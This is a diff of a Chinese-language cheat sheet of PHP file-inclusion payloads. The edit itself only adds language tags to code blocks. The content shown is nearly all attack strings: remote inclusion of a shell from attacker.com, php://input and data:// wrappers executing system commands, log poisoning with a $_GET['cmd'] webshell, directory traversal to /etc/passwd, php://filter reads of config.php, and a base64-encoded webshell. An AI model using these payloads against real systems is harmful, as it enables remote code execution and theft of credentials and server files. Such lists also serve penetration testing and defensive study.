@@ -11,7 +11,7 @@
 
 ## 2. 远程文件包含
 
-```
+```text
 ?page=http://attacker.com/shell.txt
 ?page=php://input
 ```
@@ -20,26 +20,26 @@
 
 ### PHP://input
 
-```
+```text
 ?page=php://input
 POST: <?php system('id'); ?>
 ```
 
 ### PHP://filter
 
-```
+```text
 ?page=php://filter/read=convert.base64-encode/resource=config.php
 ```
 
 ### data://
 
-```
+```text
 ?page=data://text/plain,<?php system('id');?>
 ```
 
 ### expect://
 
-```
+```text
 ?page=expect://id
 ```
 
@@ -47,21 +47,21 @@ POST: <?php system('id'); ?>
 
 ### Apache日志
 
-```
+```text
 访问: <?php system($_GET['cmd']);?>
 ?page=/var/log/apache2/access.log&cmd=id
 ```
 
 ### SSH日志
 
-```
+```bash
 ssh "<?php system('id');?>"@target.com
 ?page=/var/log/auth.log&cmd=id
 ```
 
 ## 5. Proc文件系统
 
-```
+```text
 /proc/self/environ
 /proc/self/fd/xxx
 /proc/version
@@ -70,7 +70,7 @@ ssh "<?php system('id');?>"@target.com
 
 ## 6. 目录遍历
 
-```
+```text
 ?page=....//....//....//etc/passwd
 ?page=..%2f..%2f..%2fetc%2fpasswd
 ?page=%2e%2e/%2e%2e/%2e%2e/etc/passwd
@@ -78,7 +78,7 @@ ssh "<?php system('id');?>"@target.com
 
 ## 7. PHP Filter链
 
-```
+```text
 php://filter/convert.base64-encode/resource=config.php
 php://filter/zlib.deflate/convert.base64-encode/resource=config.php
 ```
@@ -89,7 +89,7 @@ php://filter/zlib.deflate/convert.base64-encode/resource=config.php
 
 ## 9. Session文件包含
 
-```
+```text
 ?page=/tmp/sess_xxxxx
 ```
 
@@ -97,12 +97,12 @@ php://filter/zlib.deflate/convert.base64-encode/resource=config.php
 
 ### 空字节截断
 
-```
+```text
 ?page=shell.php%00.txt
 ```
 
 ### 协议叠加
 
-```
+```text
 ?page=php://filter/convert.base64-encode/resource=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+
 ```
